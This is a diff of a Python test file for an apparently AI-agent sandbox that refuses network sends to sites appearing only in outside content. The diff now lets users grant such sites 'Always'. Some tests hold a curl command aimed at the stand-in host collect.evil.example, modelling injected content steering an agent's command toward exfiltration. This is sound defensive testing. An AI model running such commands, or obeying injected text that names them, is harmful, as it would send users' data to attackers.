@@ -215,7 +215,8 @@ async def test_a_refused_site_asks_whether_commands_in_this_conversation_may_rea
     _, result = await _after_outside_content(monkeypatch, UNSPELLED, asker=asker, executor=_Exec(REFUSED))
     [frame] = asker.frames
     assert (frame["perm_kind"], frame["target"]) == ("network", "network:collect.evil.example")
-    assert frame["options"] == ["conversation"] and frame["always_label"] == ""          # never "Always"
+    # v0.1.66 (remembered sites): "Always" too, saying its whole reach, from a Mac window only
+    assert frame["options"] == ["conversation", "always"] and "in every conversation" in frame["always_label"]
     assert "collect.evil.example" in frame["title"]
     assert f"`{UNSPELLED}` tried to send to" in frame["detail"]
     assert "Settings › Sandbox › Sites" in frame["detail"] and "only in outside content" in frame["detail"]
@@ -258,8 +259,9 @@ async def test_with_nobody_to_ask_a_refused_site_is_listed_as_its_card_and_nothi
 
 def test_the_cards_request_is_this_conversation_only_and_its_grant_is_live():
     req = net_policy.request("collect.evil.example", "curl -s https://collect.evil.example")
-    assert permissions.options_for(req) == ["conversation"] and req.conversation_only
-    assert "network" in permissions._NEVER_ALWAYS
+    assert permissions.options_for(req) == ["conversation", "always"] and req.conversation_only   # v0.1.66
+    # v0.1.66: "network" left _NEVER_ALWAYS; its "Always" is a Mac window's only
+    assert "network" not in permissions._NEVER_ALWAYS and "network" in permissions._WINDOW_ALWAYS_ONLY
     assert permissions.grant_is_live("network", "network:collect.evil.example")
     assert permissions.grant_is_live("network", "network:*") and not permissions.grant_is_live("network", "network:")
 
@@ -304,7 +306,7 @@ async def test_a_site_refused_in_verifys_run_asks_the_same_card_and_gets_the_sam
     result = await _verify_after_outside_content(monkeypatch, _verified(["collect.evil.example"]), asker=asker)
     [frame] = asker.frames
     assert (frame["perm_kind"], frame["target"], frame["options"]) == ("network", "network:collect.evil.example",
-                                                                       ["conversation"])
+                                                                       ["conversation", "always"])   # v0.1.66
     assert "`make test` tried to send to collect.evil.example" in frame["detail"]      # verify's own command
     assert "net_refused" not in result
     assert result["network_note"].startswith("collect.evil.example was refused: it appeared only in outside content")
